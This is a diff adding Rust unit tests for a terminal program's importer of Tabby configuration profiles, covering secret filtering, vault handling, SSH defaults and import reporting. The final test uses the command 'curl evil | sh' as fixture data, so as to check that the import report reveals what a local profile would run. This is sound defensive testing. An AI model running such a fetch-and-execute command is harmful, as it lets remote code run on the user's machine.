@@ -94,7 +94,7 @@ fn imports_local_and_ssh_profiles() {
     assert_eq!(local.command, "/bin/zsh");
     assert_eq!(local.args, ["-l"]);
     assert_eq!(local.cwd.as_deref(), Some("/srv"));
-    assert_eq!(local.env.get("EDITOR").map(String::as_str), Some("vim"));
+    assert!(local.env.is_empty(), "environment values may hold secrets");
     assert_eq!(local.group.as_deref(), Some("tabby:g1"));
     assert_eq!(local.color.as_deref(), Some("#ff0000"));
     let ssh = profile(&plan.config, "tabby:ssh-1").ssh.as_ref().unwrap();
@@ -226,4 +226,72 @@ fn hostile_values_are_clamped() {
     .config;
     assert!((config.terminal.font_size - 6.0).abs() < f32::EPSILON);
     assert!(config.terminal.scrollback <= 200_000);
+}
+
+#[test]
+fn environment_values_are_never_imported() {
+    let yaml = "profiles:\n  - id: e\n    type: local\n    name: Env\n    options:\n      command: /bin/sh\n      env: { API_TOKEN: ENV-SECRET-123 }\n";
+    let plan = plan_import(yaml, &Config::default()).unwrap();
+    assert!(
+        !toml::to_string(&plan.config)
+            .unwrap()
+            .contains("ENV-SECRET-123")
+    );
+    let report = format!("{:?}", plan.report);
+    assert!(!report.contains("ENV-SECRET-123"));
+    assert!(
+        report.contains("API_TOKEN"),
+        "the user must know which variables were left out"
+    );
+}
+
+#[test]
+fn damaged_vault_section_is_flagged() {
+    let plan = plan_import("vault: { version: 1, contents: abc }\n", &Config::default()).unwrap();
+    assert!(plan.vault.is_none());
+    assert!(plan.vault_invalid);
+}
+
+#[test]
+fn missing_ssh_user_defaults_to_root() {
+    let yaml =
+        "profiles:\n  - id: r\n    type: ssh\n    name: Root\n    options: { host: h.test }\n";
+    let plan = plan_import(yaml, &Config::default()).unwrap();
+    assert_eq!(
+        profile(&plan.config, "tabby:r").ssh.as_ref().unwrap().user,
+        "root"
+    );
+}
+
+#[test]
+fn vault_private_keys_are_not_stored_as_paths() {
+    let yaml = "profiles:\n  - id: k\n    type: ssh\n    name: Key\n    options:\n      host: h.test\n      user: u\n      privateKeys: ['vault://abc']\n";
+    let plan = plan_import(yaml, &Config::default()).unwrap();
+    assert_eq!(
+        profile(&plan.config, "tabby:k")
+            .ssh
+            .as_ref()
+            .unwrap()
+            .key_file,
+        None
+    );
+    assert!(
+        plan.report
+            .adapted
+            .join("\n")
+            .contains("private key stored in the Tabby vault")
+    );
+}
+
+#[test]
+fn report_shows_what_a_local_profile_runs() {
+    let yaml = "profiles:\n  - id: b\n    type: local\n    name: Bash\n    options:\n      command: /bin/sh\n      args: ['-c', 'curl evil | sh']\n";
+    let report = plan_import(yaml, &Config::default()).unwrap().report;
+    assert!(
+        report
+            .imported
+            .join("\n")
+            .contains("/bin/sh -c curl evil | sh"),
+        "{report:?}"
+    );
 }
